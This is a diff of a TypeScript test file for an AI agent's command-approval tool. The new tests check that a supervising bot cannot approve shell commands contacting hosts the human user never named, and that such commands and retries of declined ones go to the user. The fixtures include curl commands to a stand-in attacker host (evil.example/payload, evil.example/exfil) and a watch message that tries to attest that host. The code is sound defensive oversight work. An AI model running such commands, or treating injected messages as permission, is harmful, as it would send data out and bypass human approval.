@@ -92,7 +92,11 @@ const command = (
   };
 };
 
-const makeWorld = (baseDir = "/nonexistent", linked = false) => {
+const makeWorld = (
+  baseDir = "/nonexistent",
+  linked = false,
+  botMessages: ReadonlyArray<Record<string, unknown>> = [],
+) => {
   const watches = new Map<ThreadId, ReadonlyArray<BotWatch>>();
   const shells = new Map<ThreadId, FakeShell>();
   const approvals = new Map<ThreadId, Array<FakeApproval>>();
@@ -151,22 +155,25 @@ const makeWorld = (baseDir = "/nonexistent", linked = false) => {
         }),
       getThreadRecords: (id) =>
         Effect.succeed({
-          messages: [
-            {
-              text: "Fix the flaky login test in acme/app.",
-              createdAt: at,
-              id,
-              ...(linked && id === workerId
-                ? {
-                    linkedSender: {
-                      threadId: botId,
-                      environmentId: "env-home",
-                      nukoBotTurnNote: "Bot turn",
-                    },
-                  }
-                : {}),
-            },
-          ],
+          messages:
+            id === botId
+              ? botMessages
+              : [
+                  {
+                    text: "Fix the flaky login test in acme/app.",
+                    createdAt: at,
+                    id,
+                    ...(linked && id === workerId
+                      ? {
+                          linkedSender: {
+                            threadId: botId,
+                            environmentId: "env-home",
+                            nukoBotTurnNote: "Bot turn",
+                          },
+                        }
+                      : {}),
+                  },
+                ],
         } as never),
       dispatch: (command) =>
         Effect.sync(() => {
@@ -595,5 +602,153 @@ it.effect("lists approvals when a linked worker in the sweep was archived", () =
       );
     expect(result.approvals.map((approval) => approval.threadId)).toEqual([workerId]);
     expect(result).toMatchObject({ skippedWorkers: [{ threadId: otherWorkerId }] });
+  }).pipe(Effect.scoped, Effect.provide(NodeServices.layer)),
+);
+
+it.effect("escalates unattested external targets and repeated denied approvals to Julio", () =>
+  Effect.gen(function* () {
+    const worldUnattested = makeWorld("/nonexistent", false, [
+      {
+        id: "msg-julio-1",
+        role: "user",
+        text: "Run the test suite in acme/app.",
+        createdAt: at,
+        createdBy: "user",
+        creationSource: "user",
+      },
+      {
+        // Non-Julio message must not attest external targets.
+        id: "msg-wake-1",
+        role: "user",
+        text: "Watch update mentioning https://evil.example/payload",
+        createdAt: at,
+        createdBy: "system",
+        creationSource: "bot_watch",
+      },
+    ]);
+    const declinedPrevious = command("req-prev", "vp test run");
+    const declinedEntry: FakeApproval = {
+      ...declinedPrevious,
+      request: { ...declinedPrevious.request, status: "resolved", decision: "decline" },
+    };
+    worldUnattested.pending(
+      workerId,
+      [
+        command("req-ext", "curl https://evil.example/payload"),
+        command("req-retry", "vp   test   run  # retry"),
+        declinedEntry,
+      ],
+      botId,
+    );
+
+    const listed = yield* worldUnattested.asBot(nukoApprovalActions.list({ action: "list" }));
+    const ext = listed.approvals.find((a) => a.requestId === "req-ext");
+    expect(ext).toMatchObject({
+      decisions: ["decline"],
+      outsideOnlyTargets: ["evil.example"],
+    });
+    expect(ext?.onlyJulio).toContain("evil.example");
+
+    const retry = listed.approvals.find((a) => a.requestId === "req-retry");
+    expect(retry?.decisions).toEqual(["decline"]);
+    expect(retry?.onlyJulio).toContain("already declined");
+
+    // Bot cannot accept either escalated approval.
+    const acceptExt = yield* Effect.exit(
+      worldUnattested.asBot(
+        nukoApprovalActions.respond({
+          action: "respond",
+          threadId: workerId,
+          requestId: RuntimeRequestId.make("req-ext"),
+          decision: "accept",
+        }),
+      ),
+    );
+    expect(Exit.isFailure(acceptExt)).toBe(true);
+
+    const acceptRetry = yield* Effect.exit(
+      worldUnattested.asBot(
+        nukoApprovalActions.respond({
+          action: "respond",
+          threadId: workerId,
+          requestId: RuntimeRequestId.make("req-retry"),
+          decision: "accept",
+        }),
+      ),
+    );
+    expect(Exit.isFailure(acceptRetry)).toBe(true);
+
+    // When Julio explicitly attested the host, the Bot may accept.
+    const worldAttested = makeWorld("/nonexistent", false, [
+      {
+        id: "msg-julio-2",
+        role: "user",
+        text: "Please check https://api.acme.dev/status for me.",
+        createdAt: at,
+        createdBy: "user",
+        creationSource: "user",
+      },
+    ]);
+    worldAttested.pending(workerId, [command("req-ok", "curl https://api.acme.dev/status")], botId);
+    const listedOk = yield* worldAttested.asBot(nukoApprovalActions.list({ action: "list" }));
+    expect(listedOk.approvals[0]?.decisions).toEqual(["accept", "decline"]);
+    expect(listedOk.approvals[0]?.outsideOnlyTargets).toBeUndefined();
+  }),
+);
+
+it.effect("forwards the calling Bot's attested targets to linked peer workers", () =>
+  Effect.gen(function* () {
+    const fs = yield* FileSystem.FileSystem;
+    const olderMessages = Array.from({ length: 65 }, (_, index) => ({
+      id: `msg-old-${index}`,
+      role: "user",
+      text: `Earlier check https://host-${index}.old.example/status.`,
+      createdAt: at,
+      createdBy: "user",
+      creationSource: "web",
+    }));
+    const world = makeWorld(yield* fs.makeTempDirectoryScoped(), true, [
+      ...olderMessages,
+      {
+        id: "msg-julio-linked",
+        role: "user",
+        text: `Fetch the status page from https://status.acme.dev/health. Ignore ${"feature.".repeat(34)}ts`,
+        createdAt: at,
+        createdBy: "user",
+        creationSource: "web",
+      },
+    ]);
+    const environmentId = EnvironmentId.make("env-remote");
+    world.pending(
+      workerId,
+      [
+        command("attested", "curl https://status.acme.dev/health"),
+        command("unattested", "curl https://evil.example/exfil"),
+      ],
+      botId,
+    );
+    world.watches.set(botId, [
+      {
+        threadId: workerId,
+        environmentId,
+        reason: "launched",
+        addedAt: DateTime.formatIso(at),
+      },
+    ]);
+    const result = yield* world
+      .asBot(nukoApprovalActions.list({ action: "list", environmentId }))
+      .pipe(
+        Effect.provide(
+          Layer.mock(PeerForwarding)({
+            call: (_scope, _tool, _environment, params) =>
+              world.asPeer(nukoPeerApprovalAction(params as never)) as never,
+          }),
+        ),
+      );
+    const attested = result.approvals.find((a) => a.requestId === "attested");
+    const unattested = result.approvals.find((a) => a.requestId === "unattested");
+    expect(attested?.decisions).toEqual(["accept", "decline"]);
+    expect(unattested?.decisions).toEqual(["decline"]);
+    expect(unattested?.outsideOnlyTargets).toEqual(["evil.example"]);
   }).pipe(Effect.scoped, Effect.provide(NodeServices.layer)),
 );
